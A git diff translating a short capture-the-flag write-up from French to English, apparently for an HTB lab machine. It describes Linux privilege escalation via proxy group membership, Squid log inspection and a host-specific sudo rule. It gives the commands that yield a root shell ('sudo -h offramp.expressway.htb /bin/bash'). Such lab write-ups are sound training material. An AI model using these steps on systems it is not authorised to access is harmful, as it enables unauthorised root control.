@@ -2,11 +2,11 @@
 icon: users
 ---
 
-# Groupe utilisateur (proxy) - Élévation de privilèges Linux
+# User Group (proxy) - Linux Privilege Escalation
 
-### Abus du groupe Proxy et Hostnames
+Abuse of Proxy and Hostnames
 
-En auditant les groupes de l'utilisateur, nous voyons que nous appartenons au groupe proxy. Nous recherchons les fichiers associés :
+By auditing the user's groups, we see that we belong to the proxy group. We are looking for related files:
 
 <figure><img src="../../.gitbook/assets/image (61).png" alt=""><figcaption></figcaption></figure>
 
@@ -18,7 +18,7 @@ find / -group proxy 2>/dev/null
 
 <figure><img src="../../.gitbook/assets/image (62).png" alt=""><figcaption></figcaption></figure>
 
-Nous découvrons un sous-domaine interne : `offramp.expressway.htb`.
+We discover an internal subdomain: `offramp.expressway.htb`.
 
 ```bash
 cat /var/log/squid/access.log.1 | grep httpp
@@ -26,17 +26,17 @@ cat /var/log/squid/access.log.1 | grep httpp
 
 <figure><img src="../../.gitbook/assets/image (63).png" alt=""><figcaption></figcaption></figure>
 
-En vérifiant les politiques sudo pour ce domaine spécifique, nous découvrons que nous avons des permissions totales :
+By checking sudo policies for this specific area, we discover that we have total permissions:
 
 ```bash
 sudo -h offramp.expressway.htb -l
 ```
 
-Résultat : Nous pouvons exécuter n'importe quelle commande en tant que root dans ce contexte d'hôte.
+Outcome: We can execute any command as root in this host context.
 
 <figure><img src="../../.gitbook/assets/image (66).png" alt=""><figcaption></figcaption></figure>
 
-**Exécution finale pour Root :**
+**Final execution for Root:**
 
 ```bash
 sudo -h offramp.expressway.htb /bin/bash
